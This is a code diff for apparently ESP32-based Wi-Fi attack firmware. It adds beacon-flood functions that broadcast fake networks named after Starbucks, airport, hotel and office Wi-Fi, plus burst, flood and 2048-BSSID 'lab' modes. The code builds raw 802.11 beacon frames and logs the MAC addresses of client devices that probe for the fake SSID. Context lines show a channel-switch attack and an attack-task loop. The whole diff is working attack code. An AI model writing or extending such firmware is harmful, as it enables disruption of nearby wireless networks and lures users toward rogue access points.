@@ -6,9 +6,38 @@ const char* SPAM_SSIDS[] = {
   "Free WiFi", "MikroTik", "TP-Link", "IndiHome",
   "FBI Surveillance", "Get Free Internet", "TELKOM", "Biznet",
   "AndroidAP", "iPhone Hotspot", "HUAWEI", "ZTE",
-  "Pretty Fly for WiFi", "Loading...", "Virus.exe", "Tell My WiFi Love Her"
+  "Pretty Fly for WiFi", "Loading...", "Virus.exe", "Tell My WiFi Love Her",
+  "Starbucks WiFi", "Airport Free WiFi", "Hotel Guest", "Public WiFi",
+  "Cafe Guest", "Home WiFi", "Office WiFi", "Guest Network"
 };
 const int SPAM_COUNT = sizeof(SPAM_SSIDS) / sizeof(SPAM_SSIDS[0]);
+int g_beaconMode = 0;
+const char* LAB_BEACON_SSID = "Y2K_LAB";
+
+static uint8_t g_labBssid[LAB_BSSID_COUNT][6];
+static bool g_labBssidInit = false;
+static uint16_t g_labIdx = 0;
+static unsigned long g_labStart = 0;
+static unsigned long g_labFpsSince = 0;
+static uint32_t g_labFpsBase = 0;
+static volatile uint32_t g_labFrames = 0;
+static volatile uint32_t g_labRetries = 0;
+static volatile uint32_t g_labDrops = 0;
+static volatile uint32_t g_labFps = 0;
+static uint8_t g_labClients[24][6];
+static volatile uint8_t g_labClientCount = 0;
+static portMUX_TYPE g_labMux = portMUX_INITIALIZER_UNLOCKED;
+static unsigned long g_floodFpsSince = 0;
+static uint32_t g_floodFpsBase = 0;
+static volatile uint32_t g_floodFps = 0;
+
+const char* beaconModeName() {
+  if (g_beaconMode == 1) return "BURST";
+  if (g_beaconMode == 2) return "FLOOD";
+  if (g_beaconMode == 3) return "LAB 2048";
+  if (g_beaconMode == 4) return "SSID FLOOD";
+  return "NORMAL";
+}
 
 void clientMonitorLog(const uint8_t* mac, int8_t rssi) {
   portENTER_CRITICAL(&g_clientMux);
@@ -173,23 +202,188 @@ void sendBeaconFrame(const char* ssid, const uint8_t* bssid, uint8_t ch, uint8_t
   sendWifiFrameAndCount(frame, p, true);
 }
 
+void ssidFloodTick() {
+  static uint16_t idx = 0;
+  const uint8_t ch = 1;
+  for (int n = 0; n < 8; n++) {
+    char ssid[12];
+    snprintf(ssid, sizeof(ssid), "Y2K_%04u", (unsigned)idx);
+    uint8_t mac[6] = {0x02, 0x00, 0x00,
+                      (uint8_t)((idx >> 8) & 0xFF),
+                      (uint8_t)(idx & 0xFF), 0x11};
+    sendBeaconFrame(ssid, mac, ch, 0x02);
+    idx = (idx + 1) % SSID_FLOOD_COUNT;
+  }
+  unsigned long now = millis();
+  if (now - g_floodFpsSince >= 1000) {
+    uint32_t pkts = getPacketsSent();
+    g_floodFps = (pkts - g_floodFpsBase) * 1000UL / (now - g_floodFpsSince);
+    g_floodFpsBase = pkts;
+    g_floodFpsSince = now;
+    Serial.printf("[SSIDFLOOD] pkts=%u fps=%u heap=%u\n",
+                  (unsigned)pkts, (unsigned)g_floodFps,
+                  (unsigned)ESP.getFreeHeap());
+  }
+}
+
+uint32_t getSsidFloodFps() { return g_floodFps; }
+
 void sendBeaconSpamTick() {
+  if (g_beaconMode == 4) { ssidFloodTick(); return; }
   static int idx = 0;
   static unsigned long lastHop = 0;
-  static uint8_t ch = 1;
-  if (millis() - lastHop > (unsigned long)cfg_beacon_hop_ms) {
-    ch = (ch % 13) + 1;
-    esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  static uint8_t chIdx = 0;
+  static bool macInit = false;
+  static uint8_t macPool[SPAM_COUNT][6];
+
+  if (!macInit) {
+    for (int i = 0; i < SPAM_COUNT; i++) {
+      for (int j = 0; j < 6; j++) macPool[i][j] = (uint8_t)random(256);
+      macPool[i][0] &= 0xFE;   // unicast
+      macPool[i][0] |= 0x02;   // locally administered
+    }
+    macInit = true;
+  }
+
+  const uint8_t beaconChannels[] = {1, 6, 11};
+  unsigned long dwell;
+  int burstCount;
+  if (g_beaconMode == 2) {
+    dwell = 120; burstCount = 5;
+  } else if (g_beaconMode == 1) {
+    dwell = 250; burstCount = 3;
+  } else {
+    dwell = (cfg_beacon_hop_ms < 300) ? 300 : (unsigned long)cfg_beacon_hop_ms;
+    burstCount = 1;
+  }
+  if (millis() - lastHop > dwell) {
+    chIdx = (chIdx + 1) % 3;
+    esp_wifi_set_channel(beaconChannels[chIdx], WIFI_SECOND_CHAN_NONE);
     lastHop = millis();
   }
-  uint8_t mac[6];
-  for (int i = 0; i < 6; i++) mac[i] = (uint8_t)random(256);
-  mac[0] &= 0xFE;   // unicast
-  mac[0] |= 0x02;   // locally administered
-  uint8_t akm = (idx % 2 == 0) ? 0x02 : 0x08;  // WPA2 / WPA3 bergantian
-  sendBeaconFrame(SPAM_SSIDS[idx], mac, ch, akm);
-  idx = (idx + 1) % SPAM_COUNT;
+
+  uint8_t ch = beaconChannels[chIdx];
+  for (int burst = 0; burst < burstCount; burst++) {
+    uint8_t akm = (idx % 3 == 0) ? 0x08 : 0x02; // WPA3 sesekali, dominan WPA2
+    sendBeaconFrame(SPAM_SSIDS[idx], macPool[idx], ch, akm);
+    idx = (idx + 1) % SPAM_COUNT;
+  }
 }
+
+void labBeaconInit() {
+  if (!g_labBssidInit) {
+    for (int i = 0; i < LAB_BSSID_COUNT; i++) {
+      for (int j = 0; j < 6; j++) g_labBssid[i][j] = (uint8_t)random(256);
+      g_labBssid[i][0] &= 0xFE;
+      g_labBssid[i][0] |= 0x02;
+    }
+    g_labBssidInit = true;
+  }
+  portENTER_CRITICAL(&g_labMux);
+  g_labFrames = 0;
+  g_labRetries = 0;
+  g_labDrops = 0;
+  g_labFps = 0;
+  g_labClientCount = 0;
+  g_labIdx = 0;
+  portEXIT_CRITICAL(&g_labMux);
+  g_labStart = millis();
+  g_labFpsSince = g_labStart;
+  g_labFpsBase = 0;
+}
+
+void labBeaconLogClient(const uint8_t* mac) {
+  if (!mac || (mac[0] & 0x01)) return;
+  portENTER_CRITICAL(&g_labMux);
+  for (int i = 0; i < g_labClientCount; i++) {
+    if (memcmp(g_labClients[i], mac, 6) == 0) {
+      portEXIT_CRITICAL(&g_labMux);
+      return;
+    }
+  }
+  if (g_labClientCount < 24) {
+    memcpy(g_labClients[g_labClientCount], mac, 6);
+    g_labClientCount++;
+  }
+  portEXIT_CRITICAL(&g_labMux);
+}
+
+void labBeaconTick() {
+  // LAB: 2048 BSSID stabil, channel 1 terkunci, 8 frame per tick.
+  for (int n = 0; n < 8; n++) {
+    uint16_t idx;
+    uint8_t mac[6];
+    portENTER_CRITICAL(&g_labMux);
+    idx = g_labIdx;
+    memcpy(mac, g_labBssid[idx], 6);
+    g_labIdx = (g_labIdx + 1) % LAB_BSSID_COUNT;
+    portEXIT_CRITICAL(&g_labMux);
+
+    uint8_t frame[160];
+    int len = strlen(LAB_BEACON_SSID);
+    memset(frame, 0, sizeof(frame));
+    frame[0] = 0x80; frame[1] = 0x00;
+    frame[2] = 0x00; frame[3] = 0x00;
+    memset(&frame[4], 0xFF, 6);
+    memcpy(&frame[10], mac, 6);
+    memcpy(&frame[16], mac, 6);
+    frame[22] = 0x00; frame[23] = 0x00;
+    int p = 32;
+    frame[p++] = 0x64; frame[p++] = 0x00;
+    frame[p++] = 0x11; frame[p++] = 0x04;
+    frame[p++] = 0x00; frame[p++] = (uint8_t)len;
+    memcpy(&frame[p], LAB_BEACON_SSID, len); p += len;
+    frame[p++] = 0x01; frame[p++] = 0x08;
+    frame[p++] = 0x82; frame[p++] = 0x84; frame[p++] = 0x8B; frame[p++] = 0x96;
+    frame[p++] = 0x0C; frame[p++] = 0x12; frame[p++] = 0x18; frame[p++] = 0x24;
+    frame[p++] = 0x03; frame[p++] = 0x01; frame[p++] = 0x01;
+    frame[p++] = 0x30; frame[p++] = 0x14;
+    frame[p++] = 0x01; frame[p++] = 0x00;
+    frame[p++] = 0x00; frame[p++] = 0x0F; frame[p++] = 0xAC; frame[p++] = 0x04;
+    frame[p++] = 0x01; frame[p++] = 0x00;
+    frame[p++] = 0x00; frame[p++] = 0x0F; frame[p++] = 0xAC; frame[p++] = 0x04;
+    frame[p++] = 0x01; frame[p++] = 0x00;
+    frame[p++] = 0x00; frame[p++] = 0x0F; frame[p++] = 0xAC; frame[p++] = 0x02;
+    frame[p++] = 0x00; frame[p++] = 0x00;
+
+    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, p, true);
+    if (err != ESP_OK) {
+      portENTER_CRITICAL(&g_labMux);
+      g_labRetries++;
+      portEXIT_CRITICAL(&g_labMux);
+      err = esp_wifi_80211_tx(WIFI_IF_AP, frame, p, true);
+    }
+    portENTER_CRITICAL(&g_labMux);
+    if (err == ESP_OK) g_labFrames++;
+    else g_labDrops++;
+    portEXIT_CRITICAL(&g_labMux);
+  }
+
+  unsigned long now = millis();
+  if (now - g_labFpsSince >= 1000) {
+    uint32_t frames;
+    portENTER_CRITICAL(&g_labMux);
+    frames = g_labFrames;
+    portEXIT_CRITICAL(&g_labMux);
+    g_labFps = (frames - g_labFpsBase) * 1000UL / (now - g_labFpsSince);
+    g_labFpsBase = frames;
+    g_labFpsSince = now;
+    Serial.printf("[LAB] frames=%u fps=%u retry=%u drop=%u heap=%u clients=%u\n",
+                  (unsigned)getLabFramesSent(), (unsigned)getLabFramesPerSec(),
+                  (unsigned)getLabRetries(), (unsigned)getLabDrops(),
+                  (unsigned)ESP.getFreeHeap(), (unsigned)getLabClients());
+  }
+}
+
+unsigned long labBeaconElapsedMs() {
+  return g_labStart ? (millis() - g_labStart) : 0;
+}
+
+uint32_t getLabFramesSent() { uint32_t v; portENTER_CRITICAL(&g_labMux); v=g_labFrames; portEXIT_CRITICAL(&g_labMux); return v; }
+uint32_t getLabFramesPerSec() { uint32_t v; portENTER_CRITICAL(&g_labMux); v=g_labFps; portEXIT_CRITICAL(&g_labMux); return v; }
+uint32_t getLabRetries() { uint32_t v; portENTER_CRITICAL(&g_labMux); v=g_labRetries; portEXIT_CRITICAL(&g_labMux); return v; }
+uint32_t getLabDrops() { uint32_t v; portENTER_CRITICAL(&g_labMux); v=g_labDrops; portEXIT_CRITICAL(&g_labMux); return v; }
+uint32_t getLabClients() { uint32_t v; portENTER_CRITICAL(&g_labMux); v=g_labClientCount; portEXIT_CRITICAL(&g_labMux); return v; }
 
 // ---------------------------------------------------------------------------
 // CSA Attack - Channel Switch Announcement  [PATCH 2]
@@ -288,6 +482,16 @@ void packetSniffer_cb(void* buf, wifi_promiscuous_pkt_type_t type) {
 
   if (type == WIFI_PKT_MGMT) {
     uint8_t subtype = (p[0] >> 4) & 0x0F;
+
+    if (getAttackMode() == ATK_BEACON_LAB) {
+      int off = -1;
+      if (subtype == 0x04 && sig_len >= 26 && p[24] == 0x00) off = 24;
+      else if (subtype == 0x00 && sig_len >= 30 && p[28] == 0x00) off = 28;
+      if (off >= 0 && p[off + 1] == strlen(LAB_BEACON_SSID) &&
+          memcmp(&p[off + 2], LAB_BEACON_SSID, p[off + 1]) == 0) {
+        labBeaconLogClient(&p[10]);
+      }
+    }
 
     // Deteksi deauthentication/disassociation frame di sekitar (passive monitor).
     if (subtype == 0x0C || subtype == 0x0A) {
@@ -448,6 +652,9 @@ void attackTask(void* param) {
       }
       case ATK_BEACON:
         sendBeaconSpamTick();
+        break;
+      case ATK_BEACON_LAB:
+        labBeaconTick();
         break;
       case ATK_CSA:
         sendCSATick();
